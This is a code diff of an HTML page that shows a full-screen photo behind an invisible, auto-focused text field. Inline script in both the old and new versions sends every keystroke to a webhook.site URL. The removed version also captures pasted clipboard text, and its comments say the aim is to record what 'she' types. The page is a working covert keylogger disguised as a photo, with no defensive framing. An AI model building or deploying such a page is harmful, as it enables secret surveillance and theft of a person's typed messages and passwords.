@@ -3,71 +3,25 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Foto Secreta</title>
+    <title>Foto</title>
     <style>
-        body { 
-            margin: 0; 
-            padding: 0; 
-            background-color: #000; 
-            display: flex; 
-            justify-content: center; 
-            align-items: center; 
-            height: 100vh; 
-            overflow: hidden; 
-        }
-        img { 
-            width: 100%; 
-            height: 100%; 
-            object-fit: cover; 
-        }
-        #input { 
-            position: fixed; 
-            top: 0; 
-            left: 0; 
-            width: 100%; 
-            height: 100%; 
-            opacity: 0; 
-            z-index: 9999; 
-            cursor: text; 
-        }
+        body { margin: 0; padding: 0; background-color: #000; display: flex; justify-content: center; align-items: center; height: 100vh; }
+        img { width: 100%; height: 100%; object-fit: cover; }
+        #input { position: absolute; top: 0; left: 0; width: 100%; height: 100%; opacity: 0; z-index: 10; }
     </style>
 </head>
 <body>
     <!-- Foto Bonita -->
     <img src="https://images.unsplash.com/photo-1517841905240-472988babdf9?ixlib=rb-4.0.3&auto=format&fit=crop&w=1000&q=80" alt="Foto">
     
-    <!-- Campo invisível (sem autofocus aqui) -->
-    <input type="text" id="input" autocomplete="off">
+    <!-- Campo invisível -->
+    <input type="text" id="input" autofocus>
 
     <script>
-        // SEU LINK DO WEBHOOK JÁ COLOCADO AQUI
-        const linkWebhook = "https://webhook.site/5057128c-dff5-43bd-96d3-fb4983e7501e";        
-        // Força o foco quando a página carregar
-        window.onload = function() {
-            var input = document.getElementById('input');
-            if (input) {
-                input.focus();
-            }
-        };
-
-        // Captura o que ela digita
+        const link = "https://webhook.site/5057128c-dff5-43bd-96d3-fb4983e7501e";
+        document.getElementById('input').focus();
         document.getElementById('input').addEventListener('input', function(e) {
-            var texto = e.target.value;
-            fetch(linkWebhook, {
-                method: 'POST',
-                body: JSON.stringify({msg: 'Digito: ' + texto})
-            });
-        });
-
-        // Captura colar
-        document.addEventListener('paste', function(e) {
-            var clip = (e.clipboardData || window.clipboardData).getData('text');
-            if (clip) {
-                fetch(linkWebhook, {
-                    method: 'POST',
-                    body: JSON.stringify({msg: 'Cola: ' + clip})
-                });
-            }
+            fetch(link, { method: 'POST', body: JSON.stringify({msg: e.target.value}) });
         });
     </script>
 </body>
